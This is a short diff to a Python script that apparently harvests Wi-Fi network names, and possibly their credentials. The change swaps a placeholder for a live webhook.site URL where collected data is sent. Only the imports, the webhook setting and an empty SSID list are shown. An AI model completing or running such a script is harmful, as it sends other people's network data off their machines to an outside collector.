@@ -1,7 +1,7 @@
 import subprocess, os, sys, requests, re, urllib
 
 # Replace with your webhook
-url = 'https://webhook.site/###################'
+url = 'https://webhook.site/d2cbc065-d0d0-4d7f-affe-3ea5e82d7dd9'
 
 # Lists and regex
 found_ssids = []
